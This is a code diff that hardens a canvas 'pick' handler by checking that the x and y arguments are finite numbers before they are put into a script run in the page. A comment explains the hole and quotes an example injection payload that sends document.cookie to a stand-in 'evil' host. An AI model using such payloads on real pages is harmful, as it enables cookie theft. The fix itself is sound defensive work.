@@ -5,6 +5,7 @@
  */
 import type { PageController } from '@server/domains/canvas/dependencies';
 import type { CanvasPickResult, PickOpts } from '@server/domains/canvas/types';
+import { ToolError } from '@errors/ToolError';
 import { fingerprintCanvas, resolveAdapter, buildEnv } from './shared';
 
 interface CoordInfo {
@@ -14,12 +15,34 @@ interface CoordInfo {
   canvasY: number;
 }
 
+/**
+ * Reject anything that is not a finite number before it reaches a script string.
+ *
+ * Why: `x`/`y` are interpolated bare into the script passed to
+ * `pageController.evaluate(...)` below (and into every adapter hit-test
+ * payload via `PickOpts`), which runs with full page privileges. Without this
+ * check a caller-supplied string such as
+ * `0); fetch('//evil/'+document.cookie); //` would be executed in the page.
+ * `handlePick` is exported from `./index`, so it can be called with raw args
+ * that never passed `handlers.impl.ts`'s `argNumber` coercion — and `argNumber`
+ * itself lets NaN/±Infinity through. A runtime type check at this boundary is
+ * unambiguous, and every script string is built downstream from these
+ * already-validated numbers.
+ */
+function requireFiniteNumber(args: Record<string, unknown>, key: string): number {
+  const value = args[key];
+  if (typeof value !== 'number' || !Number.isFinite(value)) {
+    throw new ToolError('VALIDATION', `Invalid ${key}: expected a finite number.`);
+  }
+  return value;
+}
+
 export async function handlePick(
   pageController: PageController,
   args: Record<string, unknown>,
 ): Promise<CanvasPickResult> {
-  const x = args['x'] as number;
-  const y = args['y'] as number;
+  const x = requireFiniteNumber(args, 'x');
+  const y = requireFiniteNumber(args, 'y');
   const canvasId = args['canvasId'] as string | undefined;
   const highlight = (args['highlight'] as boolean | undefined) ?? false;
 
